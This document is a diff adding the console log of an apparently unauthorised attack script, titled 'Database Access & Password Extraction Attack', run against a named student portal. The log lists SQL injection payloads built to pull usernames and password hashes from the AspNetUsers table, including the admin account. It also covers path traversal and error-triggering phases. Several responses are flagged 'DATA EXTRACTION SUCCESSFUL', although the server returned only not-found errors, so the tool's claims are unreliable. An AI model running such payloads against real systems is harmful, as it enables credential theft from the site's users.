@@ -1,0 +1,94 @@
+================================================================================
+[0;36mDatabase Access & Password Extraction Attack[0m
+================================================================================
+
+[0;32m[+] Authenticated session established[0m
+
+[1;33m[PHASE 1] Searching for Database Backups & Exposed Files[0m
+================================================================================
+
+[1;33m[*] Testing 34 potential database file locations...[0m
+
+
+[1;33m[PHASE 2] Advanced SQL Injection for Database Access[0m
+================================================================================
+
+[1;33m[*] Testing SQL injection in authenticated endpoints[0m
+
+[1;33m[*] Testing SQL injection in: /Student/StudentProfile/GetStudent?id=[0m
+[1;33m[*] Testing SQL injection in: /UserProfile/ProfileFull?id=[0m
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /UserProfile/ProfileFull?id=[0m
+[0;36m    Payload: ' UNION SELECT UserName,PasswordHash,Email,NULL,NULL FROM As...[0m
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /UserProfile/ProfileFull?id=[0m
+[0;36m    Payload: ' UNION SELECT UserName,PasswordHash,'',1,2 FROM AspNetUsers...[0m
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /UserProfile/ProfileFull?id=[0m
+[0;36m    Payload: ' UNION SELECT table_name,column_name,'',1,2 FROM informatio...[0m
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /UserProfile/ProfileFull?id=[0m
+[0;36m    Payload: ' AND 1=CONVERT(int,(SELECT TOP 1 UserName FROM AspNetUsers)...[0m
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /UserProfile/ProfileFull?id=[0m
+[0;36m    Payload: ' AND 1=CONVERT(int,(SELECT TOP 1 PasswordHash FROM AspNetUs...[0m
+
+[1;33m[*] Testing SQL injection in: /Student/StudentProfile?id=[0m
+[1;33m[*] Testing SQL injection in: /api/user?id=[0m
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /api/user?id=[0m
+[0;36m    Payload: ' UNION SELECT UserName,PasswordHash,Email,NULL,NULL FROM As...[0m
+
+[0;32m[!!!] DATA EXTRACTION SUCCESSFUL![0m
+{"Message":"No HTTP resource was found that matches the request URI 'https://portal.cloudcampus24.com/api/user?id=%27 UNION SELECT UserName%2CPasswordHash%2CEmail%2CNULL%2CNULL FROM AspNetUsers--%0A'."}
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /api/user?id=[0m
+[0;36m    Payload: ' UNION SELECT UserName,PasswordHash,'',1,2 FROM AspNetUsers...[0m
+
+[0;32m[!!!] DATA EXTRACTION SUCCESSFUL![0m
+{"Message":"No HTTP resource was found that matches the request URI 'https://portal.cloudcampus24.com/api/user?id=%27 UNION SELECT UserName%2CPasswordHash%2C%27%27%2C1%2C2 FROM AspNetUsers WHERE UserName LIKE %27%25admin%25%27--%0A'."}
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /api/user?id=[0m
+[0;36m    Payload: ' UNION SELECT table_name,column_name,'',1,2 FROM informatio...[0m
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /api/user?id=[0m
+[0;36m    Payload: ' AND 1=CONVERT(int,(SELECT TOP 1 UserName FROM AspNetUsers)...[0m
+
+[0;32m[!!!] POSSIBLE SQL INJECTION![0m
+[0;36m    Endpoint: /api/user?id=[0m
+[0;36m    Payload: ' AND 1=CONVERT(int,(SELECT TOP 1 PasswordHash FROM AspNetUs...[0m
+
+[0;32m[!!!] DATA EXTRACTION SUCCESSFUL![0m
+{"Message":"No HTTP resource was found that matches the request URI 'https://portal.cloudcampus24.com/api/user?id=%27 AND 1%3DCONVERT%28int%2C%28SELECT TOP 1 PasswordHash FROM AspNetUsers WHERE UserName%3D%27Admin%40dcc%27%29%29--%0A'."}
+
+
+[1;33m[PHASE 3] Local File Inclusion / Path Traversal[0m
+================================================================================
+
+[1;33m[*] Testing LFI/Path Traversal...[0m
+
+
+[1;33m[PHASE 4] Searching for Database Management Interfaces[0m
+================================================================================
+
+
+[1;33m[PHASE 5] Triggering SQL Errors for Information Disclosure[0m
+================================================================================
+
+[1;33m[*] Sending malformed requests to trigger SQL errors...[0m
+
+[0;32m[+] SQL error triggered![0m
+
+[0;32m[+] SQL error triggered![0m
+
+
+================================================================================
+[0;36mDatabase Attack Phase Complete[0m
+================================================================================
